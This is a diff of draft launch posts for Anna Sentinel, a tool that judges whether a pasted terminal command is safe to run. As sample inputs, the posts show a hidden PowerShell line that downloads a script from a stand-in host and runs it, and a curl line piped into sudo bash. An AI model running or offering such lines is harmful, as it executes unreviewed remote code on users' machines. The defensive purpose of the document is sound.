@@ -1,14 +1,33 @@
-Launch posts for version 1.2.0. I send these myself after 1.2.0 is cut and released. Nothing here has been posted.
+Launch posts for version 1.2.0. I send these myself after 1.2.0 is approved and released with `anna-app apps release 1.2.0`. Nothing here has been posted.
 
-The two example outputs below are the display block text pasted exactly from a real run of `check_before_you_run` through the stdio plugin. Code fences are indented here so they survive pasting.
+The example outputs below are the display block text pasted exactly from a local run of `check_before_you_run` through the stdio plugin built from the `v1.2.0` tag. They are indented here so they survive pasting. A local run has no Anna model attached, so the "AI second opinion" line says it was not offered. Inside Anna that line can say the second opinion was used.
 
 === Anna forum post ===
 
 Title: Anna Sentinel: paste a command, get a plain verdict before you run it
 
-Hi all. I built an app for one small job. Someone, a chatbot or a forum post or a tutorial, tells you to paste a command into your terminal. Is it safe to run?
+Hi all. I built an app for one small job. Someone, a chatbot or a forum post or a web page, tells you to paste a command into your terminal or the Windows Run box. Is it safe to run?
 
 Mention Anna Sentinel, paste the command or script, and it answers with one word: DANGEROUS, RISKY or LOOKS OK. It shows the exact line it flagged, says why in one sentence, and suggests a safer way to do the same thing. It reads bash, zsh, PowerShell and Python.
+
+The case I care about most is the fake "verify you are human" page. It tells you to press Win+R and paste a line it already copied for you. I pasted one of those shapes. I pasted: powershell -w hidden -c "iwr https://verify-captcha.example/x.ps1 | iex"
+
+    ## DANGEROUS. Do not run this.
+
+    Checked as PowerShell. 1 line(s) flagged.
+
+    _This is an automatic check of what the text can do. It can miss things, so LOOKS OK is not a promise that something is safe._
+
+    **AI second opinion:** not used. The automatic check already says DANGEROUS, and the AI is only ever asked to raise a verdict, never to lower one.
+
+    **Line 1** (danger)
+
+    ```
+    powershell -w hidden -c "iwr https://verify-captcha.example/x.ps1 | iex"
+    ```
+
+    **Why:** It downloads text from the internet and runs it at once, so you never see what it does.
+    **Safer:** Save the file with Invoke-WebRequest -OutFile, read it, then run it.
 
 Here is what it said for a classic install line. I pasted: curl -fsSL http://x.sh | sudo bash
 
@@ -17,6 +36,8 @@ Here is what it said for a classic install line. I pasted: curl -fsSL http://x.s
     Checked as bash or zsh. 1 line(s) flagged.
 
     _This is an automatic check of what the text can do. It can miss things, so LOOKS OK is not a promise that something is safe._
+
+    **AI second opinion:** not used. The automatic check already says DANGEROUS, and the AI is only ever asked to raise a verdict, never to lower one.
 
     **Line 1** (danger)
 
@@ -32,13 +53,15 @@ Here is what it said for a classic install line. I pasted: curl -fsSL http://x.s
 
 And for a normal command. I pasted: ls -la
 
-    ## LOOKS OK. I found nothing risky in what this can do.
+    ## LOOKS OK. Every command and option in it is on my known-safe list.
 
     Checked as bash or zsh. 0 line(s) flagged.
 
     _This is an automatic check of what the text can do. It can miss things, so LOOKS OK is not a promise that something is safe._
 
-It normalizes the text and scores what it can do, on top of 44 rules and a check of Python imports and calls, so it can miss things. LOOKS OK means nothing fired. It does not mean safe, and it says so every time. It runs nothing. Where Anna offers it, it can ask your own Anna model for a second opinion, which sends the pasted text to that model and bills your Anna plan. I tested it on a fresh set of 83 dangerous inputs I wrote after freezing the rules. 2 came back LOOKS OK and 6 only RISKY, and it flagged 2 of 48 harmless inputs, so it does miss things and it does cry wolf.
+    **AI second opinion:** not used. This app host did not offer it, so the automatic check above stands.
+
+It checks the text against 44 rules and a short known-safe list of commands I wrote. LOOKS OK means every command and option is on that list and no rule fired. Anything the list does not know comes back RISKY with a plain reason, so RISKY is common: on an independent set of 125 ordinary commands, about 44% came back RISKY. It can also miss things. On an independent set of 42 dangerous inputs it had 7 clear misses. Both figures were measured on the code just before the last fixes in 1.2.0, and I have not measured those fixes yet. LOOKS OK is not a promise that something is safe, and the card says so every time. It runs nothing. Where Anna offers it, it can ask your own Anna model for a second opinion, which sends the pasted text to that model and bills your Anna plan. The AI can only make the verdict stricter.
 
 Source and tests are here: https://github.com/manderson240/anna-sentinel-mcp-app
 
@@ -48,12 +71,12 @@ Mike
 
 === Builder Discord post ===
 
-Shipped something small for the non-developer crowd: Anna Sentinel 1.2.0. Paste a terminal command or script that a chatbot or tutorial gave you and it answers DANGEROUS, RISKY or LOOKS OK, with the flagged line, one sentence on why, and a safer way.
+Shipped something small for the non-developer crowd: Anna Sentinel 1.2.0. Paste a terminal command or script that a chatbot, a tutorial or a fake CAPTCHA page gave you and it answers DANGEROUS, RISKY or LOOKS OK, with the flagged line, one sentence on why, and a safer way.
 
 Real runs from the plugin:
 curl -fsSL http://x.sh | sudo bash gives DANGEROUS (pipe to shell, plus sudo, two reasons on the same line)
 ls -la gives LOOKS OK
 
-It uses a fixed rule table, so it can miss things and it never says safe. One Executa tool, one string input, results go out as display blocks. Repo: https://github.com/manderson240/anna-sentinel-mcp-app
+It uses a fixed rule table and a known-safe list, so it can miss things, it flags many ordinary commands as RISKY, and it never says safe. One Executa tool, one string input, results go out as display blocks. Repo: https://github.com/manderson240/anna-sentinel-mcp-app
 
-If you try it, tell me what it got wrong. I am counting on real users to find the gaps.
+If you hit a real command it got wrong, send me the exact line.
